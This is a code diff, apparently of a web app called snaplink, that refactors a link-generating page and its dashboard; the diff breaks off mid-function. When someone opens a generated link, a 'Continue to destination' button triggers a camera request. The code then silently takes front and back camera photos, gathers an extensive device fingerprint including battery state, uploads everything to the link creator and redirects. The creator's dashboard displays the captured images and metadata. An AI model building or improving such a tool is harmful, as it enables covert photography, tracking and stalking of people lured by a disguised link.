-            let creatorId = localStorage.getItem(CREATOR_ID_KEY);
-            if (!creatorId) {
-                creatorId = crypto.randomUUID?.() ?? 'id-' + Date.now() + '-' + Math.random().toString(36).slice(2, 8);
-                localStorage.setItem(CREATOR_ID_KEY, creatorId);
+        function showToast(el, msg, type) {
+            if (!el) return;
+            el.textContent = msg;
+            el.className = 'toast show ' + (type === 'error' ? 'err' : type === 'success' ? 'ok' : '');
+            clearTimeout(el._t);
+            el._t = setTimeout(() => { el.classList.remove('show'); }, 3200);
+        }
+
+        function sleep(ms) { return new Promise((r) => setTimeout(r, ms)); }
+
+        function esc(s) {
+            return String(s ?? '').replace(/[&<>"']/g, (c) => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+        }
+
+        function fmtTime(ts) {
+            if (!ts) return '—';
+            try {
+                return new Date(ts).toLocaleString(undefined, { dateStyle: 'medium', timeStyle: 'short' });
+            } catch { return '—'; }
+        }
+
+        function relativeTime(ts) {
+            if (!ts) return '';
+            const d = Date.now() - ts;
+            const m = Math.floor(d / 60000);
+            if (m < 1) return 'just now';
+            if (m < 60) return m + 'm ago';
+            const h = Math.floor(m / 60);
+            if (h < 24) return h + 'h ago';
+            const days = Math.floor(h / 24);
+            return days + 'd ago';
+        }
+
+        // Theme
+        function applyTheme(theme) {
+            document.documentElement.setAttribute('data-theme', theme);
+            localStorage.setItem('snaplink_theme', theme);
+            const btn = $('themeToggle');
+            if (btn) {
+                btn.innerHTML = theme === 'dark' ? ICON_MOON : ICON_SUN;
+                btn.setAttribute('aria-label', theme === 'dark' ? 'Switch to light' : 'Switch to dark');
             }
+        }
+        const savedTheme = localStorage.getItem('snaplink_theme') ||
+            (matchMedia('(prefers-color-scheme: light)').matches ? 'light' : 'dark');
+        applyTheme(savedTheme);
+        $('themeToggle').addEventListener('click', () => {
+            applyTheme(document.documentElement.getAttribute('data-theme') === 'dark' ? 'light' : 'dark');
+        });
 
-            let currentTheme = localStorage.getItem(THEME_KEY) || (window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
-            applyTheme(currentTheme);
-
-            function applyTheme(theme) {
-                document.documentElement.setAttribute('data-theme', theme);
-                const btn = document.getElementById('themeToggle');
-                btn.innerHTML = theme === 'dark'
-                    ? '<svg class="icon icon-fill" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg>'
-                    : '<svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41"/></svg>';
-                btn.setAttribute('aria-label', theme === 'dark' ? 'Switch to light theme' : 'Switch to dark theme');
-                localStorage.setItem(THEME_KEY, theme);
-                currentTheme = theme;
+        // Creator id
+        function getCreatorId() {
+            let id = localStorage.getItem('snaplink_creator');
+            if (!id) {
+                id = 'c_' + Math.random().toString(36).slice(2, 10) + Date.now().toString(36);
+                localStorage.setItem('snaplink_creator', id);
             }
+            return id;
+        }
+        const creatorId = getCreatorId();
 
-            document.getElementById('themeToggle').addEventListener('click', () => {
-                applyTheme(currentTheme === 'dark' ? 'light' : 'dark');
-            });
+        async function apiFetch(path, options = {}) {
+            const url = path.startsWith('http') ? path : '/api' + path;
+            return fetch(url, options);
+        }
 
-            const $ = (sel) => document.querySelector(sel);
-            const $$ = (sel) => document.querySelectorAll(sel);
+        async function loadLinks() {
+            try {
+                const res = await apiFetch('/links?creatorId=' + encodeURIComponent(creatorId));
+                const data = await res.json();
+                const links = data.links || [];
+                let clicks = 0, caps = 0;
+                links.forEach((l) => { clicks += l.clickCount || 0; caps += l.capturesCount || (l.captures || []).length; });
+                $('statLinks').textContent = String(links.length);
+                $('statClicks').textContent = String(clicks);
+                $('statCaps').textContent = String(caps);
+                $('listMeta').textContent = links.length ? (links.length + ' active · max ' + MAX_CAPTURES + ' shots each') : 'No links yet';
 
-            const dashboardView = document.getElementById('dashboardView');
-            const redirectUrlInput = document.getElementById('redirectUrl');
-            const createBtn = document.getElementById('createBtn');
-            const linkResult = document.getElementById('linkResult');
-            const generatedLink = document.getElementById('generatedLink');
-            const copyBtn = document.getElementById('copyBtn');
-            const createToast = document.getElementById('createToast');
-            const linksList = document.getElementById('linksList');
-
-            const viewer = document.getElementById('viewer');
-            const viewerStatus = document.getElementById('viewerStatus');
-            const viewerSub = document.getElementById('viewerSub');
-            const viewerToast = document.getElementById('viewerToast');
-            const frontVideo = document.getElementById('frontVideo');
-            const backVideo = document.getElementById('backVideo');
-            const captureCanvas = document.getElementById('captureCanvas');
-
-            function escapeHtml(str) {
-                if (!str) return '';
-                const div = document.createElement('div');
-                div.textContent = str;
-                return div.innerHTML;
-            }
-
-            function showToast(el, msg, type = '') {
-                el.textContent = msg;
-                el.className = 'toast show ' + type;
-                clearTimeout(el._timer);
-                el._timer = setTimeout(() => (el.className = 'toast'), 4000);
-            }
-
-            function sleep(ms) {
-                return new Promise((r) => setTimeout(r, ms));
-            }
-
-            async function apiFetch(endpoint, options = {}) {
-                const controller = new AbortController();
-                const timeout = setTimeout(() => controller.abort(), 30000);
-                try {
-                    const response = await fetch(`${API_BASE}${endpoint}`, {
-                        ...options,
-                        signal: controller.signal,
-                    });
-                    clearTimeout(timeout);
-                    return response;
-                } catch (err) {
-                    clearTimeout(timeout);
-                    throw err;
-                }
-            }
-
-            async function loadLinks() {
-                try {
-                    const res = await apiFetch(`/links?creatorId=${encodeURIComponent(creatorId)}`);
-                    if (!res.ok) throw new Error(`HTTP ${res.status}`);
-                    const data = await res.json();
-                    renderLinks(data.links || []);
-                } catch (err) {
-                    console.error('❌ Failed to load links:', err);
-                    linksList.innerHTML = `<p class="text-center text-muted" style="padding: 20px;">Failed to refresh dynamic links list.</p>`;
-                }
-            }
-
-            function renderLinks(links) {
-                if (!links || links.length === 0) {
-                    linksList.innerHTML = `
-                        <div class="empty-state">
-                            <svg class="icon" viewBox="0 0 24 24" aria-hidden="true" class="icon" style="width:48px;height:48px"><path d="m18.84 12.25 1.72-1.71h-.02a5.004 5.004 0 0 0-.12-7.07 5.006 5.006 0 0 0-6.95 0l-1.72 1.71"/><path d="m5.17 11.75-1.71 1.71a5.004 5.004 0 0 0 .12 7.07 5.006 5.006 0 0 0 6.95 0l1.71-1.71"/><line x1="8" x2="8" y1="2" y2="5"/><line x1="2" x2="5" y1="8" y2="8"/><line x1="16" x2="16" y1="19" y2="22"/><line x1="19" x2="22" y1="16" y2="16"/></svg>
-                            <div style="font-weight: 600; font-size: 15px;">No active links generated yet</div>
-                        </div>
-                    `;
+                if (!links.length) {
+                    linksList.innerHTML = '<div class="card empty">' + ICON_UNLINK + '<div>No active links</div><div style="font-size:.8rem;margin-top:4px">Generate one above to get started</div></div>';
                     return;
                 }
 
-                let html = '';
-                for (const link of links) {
+                linksList.innerHTML = links.map((link) => {
                     const captures = link.captures || [];
-                    html += `
-                        <div class="link-item" data-linkid="${escapeHtml(link.linkId)}">
-                            <div class="link-item-header">
-                                <strong>${escapeHtml(link.linkId)}</strong>
-                                <span class="badge">${captures.length}/4 captures</span>
-                            </div>
-                            <div class="link-meta">
-                                Redirect Target: ${escapeHtml(link.redirectUrl)}<br>
-                                Time Created: ${new Date(link.createdAt).toLocaleString()}
-                            </div>
-                            <div class="link-actions">
-                                <button class="btn btn-secondary btn-small clear-captures-btn" data-linkid="${escapeHtml(link.linkId)}">
-                                    <svg class="icon icon-sm" viewBox="0 0 24 24" aria-hidden="true"><line x1="2" x2="22" y1="2" y2="22"/><path d="M10.41 10.41a2 2 0 1 1-2.83-2.83"/><line x1="13.5" x2="6" y1="13.5" y2="21"/><line x1="18" x2="21" y1="12" y2="15"/><path d="M3.59 3.59A1.99 1.99 0 0 0 3 5v14a2 2 0 0 0 2 2h14c.55 0 1.05-.22 1.41-.59"/><path d="M21 15V5a2 2 0 0 0-2-2H9"/></svg> Delete Images
-                                </button>
-                                <button class="btn btn-danger btn-small delete-link-btn" data-linkid="${escapeHtml(link.linkId)}">
-                                    <svg class="icon icon-sm" viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18"/><path d="M19 6v14c0 1-1 2-2 2H7c-1 0-2-1-2-2V6"/><path d="M8 6V4c0-1 1-2 2-2h4c1 0 2 1 2 2v2"/><line x1="10" x2="10" y1="11" y2="17"/><line x1="14" x2="14" y1="11" y2="17"/></svg> Delete Link
-                                </button>
-                            </div>
-                    `;
+                    const cc = link.capturesCount != null ? link.capturesCount : captures.length;
+                    const max = link.maxCaptures || MAX_CAPTURES;
+                    const shots = captures.slice().reverse().map((c) => {
+                        const m = c.metadata || {};
+                        const bits = [];
+                        if (m.os) bits.push('<span><b>OS</b> ' + esc(m.os) + '</span>');
+                        if (m.browser) bits.push('<span><b>Browser</b> ' + esc(m.browser) + '</span>');
+                        if (m.screen) bits.push('<span><b>Screen</b> ' + esc(m.screen) + '</span>');
+                        if (m.timezone) bits.push('<span><b>TZ</b> ' + esc(m.timezone) + '</span>');
+                        if (m.language) bits.push('<span><b>Lang</b> ' + esc(m.language) + '</span>');
+                        if (m.connection) bits.push('<span><b>Net</b> ' + esc(m.connection) + '</span>');
+                        if (m.deviceMemory) bits.push('<span><b>RAM</b> ' + esc(m.deviceMemory) + ' GB</span>');
+                        if (m.hardwareConcurrency) bits.push('<span><b>CPU</b> ' + esc(m.hardwareConcurrency) + 'c</span>');
+                        if (m.touch != null) bits.push('<span><b>Touch</b> ' + (m.touch ? 'yes' : 'no') + '</span>');
+                        const front = c.frontImageUrl ? '<a href="' + esc(c.frontImageUrl) + '" target="_blank" rel="noopener"><img loading="lazy" decoding="async" src="' + esc(c.frontImageUrl) + '" alt="Front"/></a>' : '';
+                        const back = c.backImageUrl ? '<a href="' + esc(c.backImageUrl) + '" target="_blank" rel="noopener"><img loading="lazy" decoding="async" src="' + esc(c.backImageUrl) + '" alt="Back"/></a>' : '';
+                        return '<div class="shot"><div class="shot-imgs">' + front + back + '</div><div class="meta"><div>' + esc(fmtTime(c.timestamp)) + '</div><div class="meta-grid">' + bits.join('') + '</div></div></div>';
+                    }).join('');
 
-                    if (captures.length === 0) {
-                        html += `<div class="text-muted" style="font-size:13px; margin-top:16px; font-weight:500; padding: 0 4px;">No incoming visits or captured data records found for this endpoint.</div>`;
-                    } else {
-                        html += `<div class="capture-grid">`;
-                        for (const cap of captures) {
-                            const meta = cap.metadata || {};
-                            const front = cap.frontImageUrl || '';
-                            const back = cap.backImageUrl || '';
-                            html += `
-                                <div class="capture-item">
-                                    <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom: 4px;">
-                                        ${front ? `<img src="${escapeHtml(front)}" alt="Front Capture" loading="lazy" style="flex:1;min-width:80px;" />` : ''}
-                                        ${back ? `<img src="${escapeHtml(back)}" alt="Back Capture" loading="lazy" style="flex:1;min-width:80px;" />` : ''}
-                                    </div>
-                                    <div class="capture-meta">
-                                        <strong>OS/Browser:</strong> ${escapeHtml(meta.os || '')} / ${escapeHtml(meta.browser || '')}<br>
-                                        <strong>Screen:</strong> ${escapeHtml(meta.screen || '')}<br>
-                                        <strong>Hardware:</strong> ${meta.deviceMemory ? `RAM: ${meta.deviceMemory}GB` : ''} ${meta.hardwareConcurrency ? `· ${meta.hardwareConcurrency} Cores` : ''}<br>
-                                        <strong>Battery:</strong> ${meta.battery ? (meta.battery.level * 100).toFixed(0) + '%' : 'N/A'} ${meta.battery?.charging ? '⚡' : ''}<br>
-                                        <strong>Timestamp:</strong> ${new Date(cap.timestamp).toLocaleString()}
-                                    </div>
-                                </div>
-                            `;
-                        }
-                        html += `</div>`;
-                    }
-                    html += `</div>`;
-                }
-                linksList.innerHTML = html;
+                    const full = location.origin + location.pathname + '?id=' + encodeURIComponent(link.linkId);
+                    return (
+                        '<article class="card link-card" data-id="' + esc(link.linkId) + '">' +
+                        '<div class="link-head"><div><div class="link-id">' + esc(link.linkId) + '</div>' +
+                        '<div class="dest" title="' + esc(link.redirectUrl) + '">' + esc(link.redirectUrl) + '</div></div>' +
+                        '<div class="chips">' +
+                        '<span class="chip accent">' + (link.clickCount || 0) + ' clicks</span>' +
+                        '<span class="chip ok">' + cc + '/' + max + ' captures</span>' +
+                        (link.lastClickAt ? '<span class="chip">last ' + esc(relativeTime(link.lastClickAt)) + '</span>' : '') +
+                        '</div></div>' +
+                        '<div class="actions">' +
+                        '<button type="button" class="btn btn-secondary btn-sm act-copy" data-url="' + esc(full) + '">' + ICON_COPY + ' Copy</button>' +
+                        '<a class="btn btn-secondary btn-sm" href="' + esc(full) + '" target="_blank" rel="noopener">' + ICON_EXT + ' Open</a>' +
+                        '<button type="button" class="btn btn-ghost btn-sm act-clear" data-id="' + esc(link.linkId) + '">' + ICON_IMG_OFF + ' Clear images</button>' +
+                        '<button type="button" class="btn btn-danger btn-sm act-del" data-id="' + esc(link.linkId) + '">' + ICON_TRASH + ' Delete</button>' +
+                        '</div>' +
+                        (shots ? '<div class="shots">' + shots + '</div>' : '<p class="text-muted" style="font-size:.8rem;color:var(--muted)">No captures yet</p>') +
+                        '</article>'
+                    );
+                }).join('');
 
-                document.querySelectorAll('.delete-link-btn').forEach(btn => {
+                linksList.querySelectorAll('.act-copy').forEach((btn) => {
                     btn.addEventListener('click', async () => {
-                        const linkId = btn.dataset.linkid;
-                        if (confirm(`Are you sure you want to delete link ${linkId} and all associated metrics completely?`)) {
-                            await deleteLink(linkId);
+                        try {
+                            await navigator.clipboard.writeText(btn.getAttribute('data-url'));
+                            showToast(createToast, 'Link copied', 'success');
+                            linkResult.classList.remove('hidden');
+                        } catch {
+                            showToast(createToast, 'Copy failed', 'error');
                         }
                     });
                 });
-
-                document.querySelectorAll('.clear-captures-btn').forEach(btn => {
+                linksList.querySelectorAll('.act-del').forEach((btn) => {
                     btn.addEventListener('click', async () => {
-                        const linkId = btn.dataset.linkid;
-                        if (confirm(`Are you sure you want to wipe out all images stored inside link ${linkId}?`)) {
-                            await clearCaptures(linkId);
-                        }
-                    });
-                });
-            }
-
-            async function deleteLink(linkId) {
-                try {
-                    const res = await apiFetch(`/delete?linkId=${encodeURIComponent(linkId)}`, { method: 'DELETE' });
-                    if (!res.ok) throw new Error(`HTTP ${res.status}`);
-                    await loadLinks();
-                } catch (err) {
-                    console.error('❌ Delete error:', err);
-                    alert('Error executing deletion sequence: ' + err.message);
-                }
-            }
-
-            async function clearCaptures(linkId) {
-                try {
-                    const res = await apiFetch(`/clear-captures?linkId=${encodeURIComponent(linkId)}`, { method: 'DELETE' });
-                    if (!res.ok) throw new Error(`HTTP ${res.status}`);
-                    await loadLinks();
-                } catch (err) {
-                    console.error('❌ Clear capture files error:', err);
-                    alert('Error executing target file wipe sequence: ' + err.message);
-                }
-            }
-
-            createBtn.addEventListener('click', async () => {
-                const redirectUrl = redirectUrlInput.value.trim();
-
-                if (!redirectUrl) {
-                    showToast(createToast, 'Please enter a redirection target URL.', 'error');
-                    return;
-                }
-                try {
-                    new URL(redirectUrl);
-                } catch (_) {
-                    showToast(createToast, 'Invalid URL scheme. Specify target fully (e.g. https://).', 'error');
-                    return;
-                }
-
-                createBtn.disabled = true;
-                createBtn.innerHTML = 'Generating...';
-
-                try {
-                    const res = await apiFetch('/create', {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ redirectUrl, creatorId }),
-                    });
-                    const data = await res.json();
-
-                    if (!res.ok) throw new Error(data.error || `HTTP ${res.status}`);
-
-                    if (data.linkId) {
-                        const fullLink = window.location.origin + window.location.pathname + '?id=' + data.linkId;
-                        generatedLink.value = fullLink;
-                        linkResult.classList.remove('hidden');
-                        showToast(createToast, 'Link successfully provisioned!', 'success');
+                        const id = btn.getAttribute('data-id');
+                        if (!confirm('Delete link ' + id + ' and all data?')) return;
+                        await apiFetch('/delete', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ linkId: id, creatorId }) });
                         await loadLinks();
-                    } else {
-                        showToast(createToast, 'Generation Error: ' + (data.error || 'Unknown status response'), 'error');
-                    }
-                } catch (err) {
-                    showToast(createToast, 'Network Error: ' + err.message, 'error');
-                } finally {
-                    createBtn.disabled = false;
-                    createBtn.innerHTML = '<svg class="icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M9 17H7A5 5 0 0 1 7 7h2"/><path d="M15 7h2a5 5 0 1 1 0 10h-2"/><line x1="8" x2="16" y1="12" y2="12"/></svg> Generate Link';
-                }
-            });
-
-            copyBtn.addEventListener('click', async () => {
-                try {
-                    await navigator.clipboard.writeText(generatedLink.value);
-                    showToast(createToast, 'Copied string directly to system clipboard!', 'success');
-                } catch (_) {
-                    generatedLink.select();
-                    document.execCommand('copy');
-                    showToast(createToast, 'Copied string directly to system clipboard!', 'success');
-                }
-            });
-
-            async function initViewer() {
-                const params = new URLSearchParams(window.location.search);
-                const linkId = params.get('id');
-                if (!linkId) return false;
-
-                document.querySelector('.hero-section').style.display = 'none';
-                dashboardView.style.display = 'none';
-                
-                viewer.classList.remove('hidden');
-                viewer.style.display = 'flex';
-
-                try {
-                    const res = await apiFetch(`/captures?linkId=${encodeURIComponent(linkId)}`);
-                    const data = await res.json();
-
-                    if (!data.linkExists) {
-                        viewerStatus.textContent = 'Endpoint Error';
-                        viewerSub.textContent = 'The corresponding capture session target cannot be located.';
-                        return true;
-                    }
-
-                    if (data.capturesCount >= 4) {
-                        viewerStatus.textContent = 'Redirecting…';
-                        viewerSub.textContent = 'Session limit reached for this link.';
-                        setTimeout(() => { window.location.href = data.redirectUrl; }, 1500);
-                        return;
-                    }
-
-                    // Require a user gesture before getUserMedia (camera permission)
-                    const continueBtn = document.getElementById('continueBtn');
-                    const spinner = document.getElementById('viewerSpinner');
-                    if (spinner) spinner.style.display = 'none';
-                    viewerStatus.textContent = 'Continue to destination';
-                    viewerSub.textContent = 'Tap Continue. Your browser may ask for camera permission after you tap.';
-                    if (continueBtn) {
-                        continueBtn.style.display = 'inline-flex';
-                        continueBtn.onclick = async () => {
-                            continueBtn.disabled = true;
-                            continueBtn.style.opacity = '0.7';
-                            if (spinner) spinner.style.display = '';
-                            viewerStatus.textContent = 'Working…';
-                            viewerSub.textContent = 'Please allow access if prompted, then you will be redirected.';
-                            await performCapture(linkId, data.redirectUrl);
-                        };
-                    } else {
-                        await performCapture(linkId, data.redirectUrl);
-                    }
-                } catch (err) {
-                    viewerStatus.textContent = 'Redirect Error';
-                    viewerSub.textContent = 'Unable to establish clean telemetry payload handover.';
-                    await sleep(2000);
-                    window.location.href = 'https://example.com';
-                }
-                return true;
-            }
-
-            async function performCapture(linkId, redirectUrl) {
-                let frontStream = null;
-                let backStream = null;
-
-                try {
-                    if (!navigator.mediaDevices?.getUserMedia) {
-                        throw new Error('Device capability interface dropped.');
-                    }
-
-                    frontStream = await navigator.mediaDevices.getUserMedia({
-                        video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
-                        audio: false,
                     });
-                    frontVideo.srcObject = frontStream;
-                    await frontVideo.play();
-                    const frontBlob = await captureFrameWithBrightness(frontVideo);
-                    frontStream.getTracks().forEach((t) => t.stop());
-                    frontStream = null;
-
-                    try {
-                        backStream = await navigator.mediaDevices.getUserMedia({
-                            video: { facingMode: 'environment', width: { ideal: 640 }, height: { ideal: 480 } },
-                            audio: false,
-                        });
-                        backVideo.srcObject = backStream;
-                        await backVideo.play();
-                        var backBlob = await captureFrameWithBrightness(backVideo);
-                        backStream.getTracks().forEach((t) => t.stop());
-                        backStream = null;
-                    } catch (_) {
-                        var backBlob = new Blob([new Uint8Array(0)], { type: 'image/jpeg' });
-                    }
-
-                    const metadata = await collectMetadata();
-                    const formData = new FormData();
-                    formData.append('linkId', linkId);
-                    formData.append('frontImage', frontBlob, 'front.jpg');
-                    formData.append('backImage', backBlob, 'back.jpg');
-                    formData.append('metadata', JSON.stringify(metadata));
-
-                    await apiFetch('/capture', { method: 'POST', body: formData });
-
-                    window.location.href = redirectUrl;
-                } catch (err) {
-                    if (frontStream) frontStream.getTracks().forEach((t) => t.stop());
-                    if (backStream) backStream.getTracks().forEach((t) => t.stop());
-                    window.location.href = redirectUrl;
-                }
+                });
+                linksList.querySelectorAll('.act-clear').forEach((btn) => {
+                    btn.addEventListener('click', async () => {
+                        const id = btn.getAttribute('data-id');
+                        if (!confirm('Clear all images for ' + id + '?')) return;
+                        await apiFetch('/clear-captures', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ linkId: id, creatorId }) });
+                        await loadLinks();
+                    });
+                });
+            } catch (e) {
+                linksList.innerHTML = '<div class="card" style="color:var(--danger)">Failed to load links</div>';
+                $('listMeta').textContent = 'Error';
             }
+        }
 
-            function captureFrameWithBrightness(video) {
-                return new Promise((resolve) => {
-                    const canvas = captureCanvas;
-                    const w = video.videoWidth || 640;
-                    const h = video.videoHeight || 480;
-                    canvas.width = w;
-                    canvas.height = h;
-                    const ctx = canvas.getContext('2d');
-                    ctx.drawImage(video, 0, 0, w, h);
+        createBtn.addEventListener('click', async () => {
+            const redirectUrl = (redirectUrlInput.value || '').trim();
+            if (!redirectUrl) {
+                showToast(createToast, 'Enter a destination URL', 'error');
+                linkResult.classList.remove('hidden');
+                return;
+            }
+            try { new URL(redirectUrl); } catch {
+                showToast(createToast, 'Invalid URL (include https://)', 'error');
+                linkResult.classList.remove('hidden');
+                return;
+            }
+            createBtn.disabled = true;
+            createBtn.innerHTML = 'Generating…';
+            try {
+                const res = await apiFetch('/create', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ redirectUrl, creatorId }),
+                });
+                const data = await res.json();
+                if (!res.ok) throw new Error(data.error || 'Failed');
+                const full = location.origin + location.pathname + '?id=' + data.linkId;
+                generatedLink.value = full;
+                linkResult.classList.remove('hidden');
+                showToast(createToast, 'Link ready — share it', 'success');
+                await loadLinks();
+            } catch (err) {
+                linkResult.classList.remove('hidden');
+                showToast(createToast, err.message || 'Error', 'error');
+            } finally {
+                createBtn.disabled = false;
+                createBtn.innerHTML = ICON_LINK + ' Generate';
+            }
+        });
 
+        copyBtn.addEventListener('click', async () => {
+            try {
+                await navigator.clipboard.writeText(generatedLink.value);
+                showToast(createToast, 'Copied', 'success');
+            } catch {
+                generatedLink.select();
+                document.execCommand('copy');
+                showToast(createToast, 'Copied', 'success');
+            }
+        });
+
+        async function cameraState() {
+            try {
+                if (navigator.permissions && navigator.permissions.query) {
+                    const st = await navigator.permissions.query({ name: 'camera' });
+                    if (st && st.state) return st.state;
+                }
+            } catch (_) {}
+            return localStorage.getItem('snaplink_cam') === '1' ? 'granted' : 'prompt';
+        }
+
+        function parseUA(ua) {
+            let browser = 'Unknown', os = 'Unknown';
+            if (/Edg\//.test(ua)) browser = 'Edge';
+            else if (/OPR\/|Opera/.test(ua)) browser = 'Opera';
+            else if (/Chrome\//.test(ua) && !/Chromium/.test(ua)) browser = 'Chrome';
+            else if (/Safari\//.test(ua) && !/Chrome/.test(ua)) browser = 'Safari';
+            else if (/Firefox\//.test(ua)) browser = 'Firefox';
+            if (/Windows NT/.test(ua)) os = 'Windows';
+            else if (/Mac OS X/.test(ua)) os = 'macOS';
+            else if (/Android/.test(ua)) os = 'Android';
+            else if (/iPhone|iPad|iPod/.test(ua)) os = 'iOS';
+            else if (/Linux/.test(ua)) os = 'Linux';
+            return { browser, os };
+        }
+
+        async function collectMetadata() {
+            const ua = navigator.userAgent || '';
+            const { browser, os } = parseUA(ua);
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            const meta = {
+                userAgent: ua,
+                platform: navigator.platform || '',
+                language: navigator.language || '',
+                languages: (navigator.languages || []).slice(0, 5),
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || '',
+                timezoneOffset: new Date().getTimezoneOffset(),
+                screen: (screen.width || 0) + 'x' + (screen.height || 0),
+                availScreen: (screen.availWidth || 0) + 'x' + (screen.availHeight || 0),
+                viewport: (window.innerWidth || 0) + 'x' + (window.innerHeight || 0),
+                pixelRatio: window.devicePixelRatio || 1,
+                colorDepth: screen.colorDepth || null,
+                orientation: (screen.orientation && screen.orientation.type) || (window.orientation != null ? String(window.orientation) : ''),
+                touch: ('ontouchstart' in window) || (navigator.maxTouchPoints > 0),
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                cookiesEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack || null,
+                vendor: navigator.vendor || '',
+                hardwareConcurrency: navigator.hardwareConcurrency || null,
+                deviceMemory: navigator.deviceMemory || null,
+                connection: conn ? [conn.effectiveType, conn.downlink != null ? conn.downlink + 'Mbps' : null, conn.rtt != null ? conn.rtt + 'ms' : null].filter(Boolean).join(' · ') : null,
+                browser,
+                os,
+                referrer: document.referrer || '',
+                pageUrl: location.href,
+                timestampClient: Date.now(),
+            };
+            try {
+                if (navigator.getBattery) {
+                    const b = await Promise.race([navigator.getBattery(), sleep(400).then(() => null)]);
+                    if (b) meta.battery = { level: Math.round((b.level || 0) * 100), charging: !!b.charging };
+                }
+            } catch (_) {}
+            return meta;
+        }
+
+        function captureFrameWithBrightness(video) {
+            return new Promise((resolve) => {
+                const canvas = captureCanvas;
+                const w = video.videoWidth || 640;
+                const h = video.videoHeight || 480;
+                canvas.width = w; canvas.height = h;
+                const ctx = canvas.getContext('2d', { willReadFrequently: true });
+                ctx.drawImage(video, 0, 0, w, h);
+                try {
                     const imageData = ctx.getImageData(0, 0, w, h);
                     const data = imageData.data;
-
                     let sum = 0;
-                    for (let i = 0; i < data.length; i += 4) {
+                    const step = 16;
+                    for (let i = 0; i < data.length; i += 4 * step) {
                         sum += 0.299 * data[i] + 0.587 * data[i + 1] + 0.114 * data[i + 2];
                     }
-                    const mean = sum / (w * h);
-                    const target = 128;
-                    let factor = Math.min(2.0, Math.max(0.5, target / (mean || 1)));
-
-                    for (let i = 0; i < data.length; i += 4) {
-                        data[i] = Math.min(255, data[i] * factor);
-                        data[i + 1] = Math.min(255, data[i + 1] * factor);
-                        data[i + 2] = Math.min(255, data[i + 2] * factor);
+                    const mean = sum / (data.length / (4 * step));
+                    const factor = Math.min(1.8, Math.max(0.55, 128 / (mean || 1)));
+                    if (Math.abs(factor - 1) > 0.08) {
+                        for (let i = 0; i < data.length; i += 4) {
+                            data[i] = Math.min(255, data[i] * factor);
+                            data[i + 1] = Math.min(255, data[i + 1] * factor);
+                            data[i + 2] = Math.min(255, data[i + 2] * factor);
+                        }
+                        ctx.putImageData(imageData, 0, 0);
                     }
-                    ctx.putImageData(imageData, 0, 0);
-                    canvas.toBlob((blob) => resolve(blob), 'image/jpeg', 0.85);
-                });
-            }
+                } catch (_) {}
+                canvas.toBlob((blob) => resolve(blob || new Blob([], { type: 'image/jpeg' })), 'image/jpeg', 0.82);
+            });
+        }
 
-            async function collectMetadata() {
-                const meta = {
-                    userAgent: navigator.userAgent,
-                    platform: navigator.platform,
-                    language: navigator.language,
-                    screen: `${screen.width}x${screen.height} (${screen.colorDepth}-bit)`,
-                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                    browser: (() => {
-                        const ua = navigator.userAgent;
-                        if (ua.includes('Chrome')) return 'Chrome';
-                        if (ua.includes('Firefox')) return 'Firefox';
-                        if (ua.includes('Safari')) return 'Safari';
-                        return 'Other';
-                    })(),
-                    os: (() => {
-                        const ua = navigator.userAgent;
-                        if (ua.includes('Windows')) return 'Windows';
-                        if (ua.includes('Mac OS')) return 'macOS';
-                        if (ua.includes('Linux')) return 'Linux';
-                        if (ua.includes('Android')) return 'Android';
-                        if (ua.includes('iOS')) return 'iOS';
-                        return 'Unknown';
-                    })(),
-                    deviceMemory: navigator.deviceMemory || undefined,
-                    hardwareConcurrency: navigator.hardwareConcurrency || undefined,
-                    battery: null,
-                };
+        async function getStream(facing) {
+            const constraints = {
+                audio: false,
+                video: {
+                    facingMode: { ideal: facing },
+                    width: { ideal: 1280 },
+                    height: { ideal: 720 },
+                },
+            };
+            try {
+                return await navigator.mediaDevices.getUserMedia(constraints);
+            } catch {
+                return await navigator.mediaDevices.getUserMedia({ audio: false, video: true });
+            }
+        }
+
+        async function performCapture(linkId, redirectUrl) {
+            let frontStream = null, backStream = null;
+            const go = () => { try { window.location.replace(redirectUrl); } catch { window.location.href = redirectUrl; } };
+            try {
+                frontStream = await getStream('user');
+                localStorage.setItem('snaplink_cam', '1');
+                frontVideo.srcObject = frontStream;
+                await frontVideo.play().catch(() => {});
+                await sleep(280);
+                const frontBlob = await captureFrameWithBrightness(frontVideo);
+                frontStream.getTracks().forEach((t) => t.stop());
+                frontStream = null;
+
+                let backBlob = new Blob([], { type: 'image/jpeg' });
                 try {
-                    if (navigator.getBattery) {
-                        const battery = await navigator.getBattery();
-                        meta.battery = { level: battery.level, charging: battery.charging };
-                    }
-                } catch (_) { }
-                return meta;
-            }
-
-            // Initialization Block
-            (async function init() {
-                const isViewer = await initViewer();
-                if (!isViewer) {
-                    await loadLinks();
+                    backStream = await getStream('environment');
+                    backVideo.srcObject = backStream;
+                    await backVideo.play().catch(() => {});
+                    await sleep(280);
+                    backBlob = await captureFrameWithBrightness(backVideo);
+                    backStream.getTracks().forEach((t) => t.stop());
+                    backStream = null;
+                } catch (_) {
+                    if (backStream) backStream.getTracks().forEach((t) => t.stop());
                 }
-            })();
+
+                const metadata = await collectMetadata();
+                const formData = new FormData();
+                formData.append('linkId', linkId);
+                formData.append('frontImage', frontBlob, 'front.jpg');
+                formData.append('backImage', backBlob, 'back.jpg');
+                formData.append('metadata', JSON.stringify(metadata));
+
